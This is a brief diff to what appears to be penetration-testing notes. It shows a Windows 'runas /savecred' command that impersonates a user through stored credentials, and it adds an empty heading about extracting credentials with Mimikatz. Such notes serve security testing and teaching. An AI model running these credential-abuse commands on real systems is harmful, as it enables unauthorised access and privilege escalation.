@@ -55,5 +55,7 @@ Currently stored credentials:
 #### Using `runas` to impersonate stored user
 ```cmd
 runas /savecred /user:SRV01\mcharles cmd
-Attempting to start cmd as user "SRV01\mcharles" 
 ```
+
+---
+## Extracting Credentials with Mimikatz
